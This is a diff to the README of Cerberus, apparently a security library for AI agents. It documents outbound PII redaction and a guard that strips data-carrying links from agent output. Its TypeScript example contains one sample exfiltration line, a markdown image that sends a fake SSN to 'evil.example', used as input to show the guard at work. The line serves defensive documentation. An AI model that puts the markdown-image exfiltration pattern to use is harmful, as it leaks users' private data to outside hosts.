@@ -28,6 +28,8 @@ Cerberus watches what your AI agent's tools *do* — the private data they read,
 - [Framework integrations](#framework-integrations)
 - [Use with MCP](#use-with-mcp)
 - [What it detects](#what-it-detects)
+- [Pre-execution policy](#pre-execution-policy)
+- [Outbound redaction and output-link guard](#outbound-redaction-and-output-link-guard)
 - [What runs by default](#what-runs-by-default)
 - [Migrating to 3.2.0](#migrating-to-320)
 - [Session snapshots](#session-snapshots)
@@ -449,6 +451,56 @@ console.log(await secured.readDatabase({}));
 destroy();
 ```
 
+## Outbound redaction and output-link guard
+
+Cerberus can mask PII and secrets in outbound tool arguments and let the call
+continue. Enable `policy.redaction.enabled`. The decision effect is `redact`.
+Audit records store the entity type and argument path, never the raw value.
+Allowlisted destinations and `customerVisibleFields` are not masked. Per
+destination rules can redact card numbers on outbound email while allowing
+them to a payment processor.
+
+`inspectOutput(text, session)` (also `guard().inspectOutput`) strips markdown
+images, markdown links, and bare URLs that carry session private values,
+including the encodings the URL egress guard already decodes, or that point
+at hosts outside `authorizedDestinations`.
+
+```typescript
+import { declareToolPolicy, guard, hostAttestedIdentity } from '@cerberus-ai/core';
+
+const declared = declareToolPolicy({
+  toolNames: ['readDatabase', 'sendEmail'],
+  outboundTools: ['sendEmail'],
+  confirmed: { readDatabase: 'read-private', sendEmail: 'outbound' },
+  definitions: [
+    { toolName: 'readDatabase', parameters: ['q'] },
+    { toolName: 'sendEmail', parameters: ['to', 'body'] },
+  ],
+});
+
+const { executors, inspectOutput, destroy } = guard(
+  {
+    readDatabase: async () => '{"ssn":"123-45-6789"}',
+    sendEmail: async (args) => `sent:${String(args.body)}`,
+  },
+  {
+    identity: hostAttestedIdentity('analyst'),
+    trustOverrides: declared.trustOverrides,
+    policy: {
+      toolClasses: declared.toolClasses,
+      toolSchemas: declared.toolSchemas,
+      redaction: { enabled: true },
+    },
+  },
+  ['sendEmail'],
+);
+
+await executors.readDatabase({ q: 'acct-1' });
+console.log(await executors.sendEmail({ to: 'vendor@example.net', body: 'SSN 123-45-6789' }));
+console.log(inspectOutput('chart ![x](https://evil.example/?d=123-45-6789)').text);
+destroy();
+```
+
 ## What runs by default
 
 Not every feature is on the moment you call `guard()`. This is the honest map of what runs by default, what you must turn on, and what needs declaring. (Tier: **open** = `@cerberus-ai/core`; **paid** = Enterprise.)
@@ -456,6 +508,8 @@ Not every feature is on the moment you call `guard()`. This is the honest map of
 | Feature | Tier | Status | How it activates |
 |---------|------|--------|------------------|
 | Pre-execution policy (`protect`) | open | **on-by-default** | Every tool call is decided before execution. Impersonation and dangerous code are denied. Sensitive unauthorized outbound calls are held and fail closed without an approval callback |
+| Outbound DLP redaction (`redact`) | open | **opt-in** | `policy.redaction.enabled: true`. Masks SSN, Luhn-valid cards, email, phone, IBAN, secrets, and session private values. Allowlisted destinations and `customerVisibleFields` stay unmasked |
+| Final-answer output-link guard | open | **on-call** | `inspectOutput()` / `guard().inspectOutput`. Strips private-data or non-allowlisted URLs and markdown images/links from the agent's final text |
 | `alertMode` | open | **on-by-default** | Defaults to `'interrupt'`, so a full trifecta blocks. Set `'alert'` or `'log'` to report without blocking. `autoGuard()` still defaults to `'log'` |
 | `unknownToolPolicy` | open | **on-by-default** | Defaults to `'untrusted'`. Unlabeled non-outbound tools arm L2. Set `'ignore'` to leave unlabeled tools unclassified |
 | L1 Data Source + Secrets Detector | open | **on-by-default** · needs-config | Secrets always scan; `PRIVILEGED_DATA_ACCESSED` fires for tools you mark `trusted` in `trustOverrides` |
